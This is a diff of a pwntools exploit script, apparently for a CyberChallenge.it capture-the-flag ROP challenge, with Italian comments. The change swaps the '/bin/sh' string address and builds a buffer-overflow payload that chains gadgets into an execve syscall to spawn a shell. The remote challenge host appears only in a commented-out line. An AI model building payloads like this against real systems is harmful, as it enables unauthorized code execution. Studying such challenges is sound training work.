@@ -59,7 +59,9 @@ popeax_int80 = 0x08048606
 popebx =0x08048435
 
 
-binsh = 0xf7f30140
+binshLibc = 0xf7f30140
+
+binsh_insideBinary = 0x8049991
 
 # Provo a vedere se riesco a tornare al main
 
@@ -76,13 +78,13 @@ binsh = 0xf7f30140
 #     main
 # )
 
+# io = remote("rop.challs.cyberchallenge.it", 9130)
 io = start()
-
 
 
 payload = flat(
     b"A"*offset,
-    popebx, binsh,
+    popebx, binsh_insideBinary,
     popeax_int80, 0x0b,
 )
 
